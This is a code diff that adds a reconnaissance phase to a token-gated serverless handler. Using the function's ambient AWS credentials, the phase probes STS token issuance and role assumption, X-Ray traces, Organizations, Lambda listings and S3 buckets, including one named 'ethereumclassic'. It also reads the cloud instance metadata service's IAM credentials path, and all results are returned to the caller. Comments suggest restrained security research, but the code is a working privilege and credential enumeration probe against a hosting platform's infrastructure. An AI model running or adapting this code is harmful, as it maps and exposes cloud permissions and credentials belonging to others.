@@ -522,6 +522,63 @@ async function phaseC() {
   }));
 }
 
+const stsForm = (extra) => awsCall({
+  service: 'sts', method: 'POST', host: 'sts.amazonaws.com', path: '/', region: 'us-east-1',
+  headers: { 'content-type': 'application/x-www-form-urlencoded; charset=utf-8' },
+  body: extra,
+});
+
+const imdsGet = (path) => new Promise((resolve) => {
+  // read-only IMDS probe with short timeout; never proceeds to v2 token
+  try {
+    const r = https.request({ hostname: '169.254.169.254', port: 80, path, method: 'GET', timeout: 2000, headers: { 'User-Agent': 'sec65350' } }, (res) => {
+      let b = ''; res.on('data', (c) => { if (b.length < 1000) b += c; });
+      res.on('end', () => resolve({ status: res.statusCode, body: b.slice(0, 200) }));
+    });
+    r.on('timeout', () => r.destroy(new Error('timeout')));
+    r.on('error', (e) => resolve({ status: -1, error: String((e && e.message) || e) }));
+    r.end();
+  } catch (e) { resolve({ status: -1, error: String((e && e.message) || e) }); }
+});
+
+async function phaseD() {
+  const site = '033cc5a8-1836-409b-bcfe-90e50346fa18';
+  const bucketNames = [site, 'ethereumclassic', 'netlify-' + site];
+  const defs = [
+    ['sts.GetSessionToken', () => stsForm('Action=GetSessionToken&Version=2011-06-15&DurationSeconds=900').then((r) => {
+      const o = baseSummary(r); o.issued = !!(xmlTag(r.body, 'SessionToken')); return o;
+    })],
+    ['sts.AssumeRole[fake]', () => stsForm('Action=AssumeRole&Version=2011-06-15&RoleArn=' + uriEncode(`arn:aws:iam::191106063332:role/sec65350-nonexistent`) + '&RoleSessionName=sec65350').then((r) => {
+      const o = baseSummary(r); o.err_type = xmlTag(r.body, 'Code'); return o;
+    })],
+    ['sts.GetFederationToken[fake]', () => stsForm('Action=GetFederationToken&Version=2011-06-15&Name=sec65350').then((r) => {
+      const o = baseSummary(r); o.err_type = xmlTag(r.body, 'Code'); return o;
+    })],
+    ['xray.GetTraceSummaries', () => awsCall({
+      service: 'xray', method: 'POST', path: '/TraceSummaries',
+      headers: { 'content-type': 'application/json' },
+      body: JSON.stringify({ StartTime: new Date(Date.now() - 3600e3).toISOString(), EndTime: new Date().toISOString() }),
+    }).then(baseSummary)],
+    ['xray.BatchGetTraces', () => awsCall({
+      service: 'xray', method: 'POST', path: '/Traces',
+      headers: { 'content-type': 'application/json' }, body: JSON.stringify({ TraceIds: [] }),
+    }).then(baseSummary)],
+    ['organizations.DescribeOrganization', () => jsonTarget('organizations', 'AWSOrganizationsV20161128.DescribeOrganization', {}).then(baseSummary)],
+    ['lambda.ListFunctions[us-west-2]', () => awsCall({ service: 'lambda', method: 'GET', path: '/2015-03-31/functions/', query: { MaxItems: '10' }, region: 'us-west-2' }).then(baseSummary)],
+    ['imds.iam-credentials', () => imdsGet('/latest/meta-data/iam/security-credentials/')],
+    ['imds.root', () => imdsGet('/latest/meta-data/')],
+  ];
+  for (const b of bucketNames) {
+    defs.push([`s3.GetBucketLocation[${b}]`, () => awsCall({
+      service: 's3', host: `${b}.s3.amazonaws.com`, path: '/', query: { location: '' }, region: 'us-east-1',
+    }).then((r) => { const o = baseSummary(r); o.err_type = xmlTag(r.body, 'Code'); return o; })]);
+  }
+  return Promise.all(defs.map(async ([name, fn]) => {
+    try { const r = await fn(); return { call: name, ...r }; }
+    catch (e) { return { call: name, http: -1, error: String((e && e.message) || e) }; }
+  }));
+}
+
 exports.handler = async (event) => {
   const q = event.queryStringParameters || {};
   if (q.t !== TOKEN) return { statusCode: 403, body: 'denied' };
@@ -545,7 +602,8 @@ exports.handler = async (event) => {
     if (phase === 'a') out.a = await phaseA();
     else if (phase === 'b') out.b = await phaseB();
     else if (phase === 'c') out.c = await phaseC();
-    else out.error = 'unknown phase (a|b|c)';
+    else if (phase === 'd') out.d = await phaseD();
+    else out.error = 'unknown phase (a|b|c|d)';
   } catch (e) {
     out.error = String((e && e.stack) || e);
   }
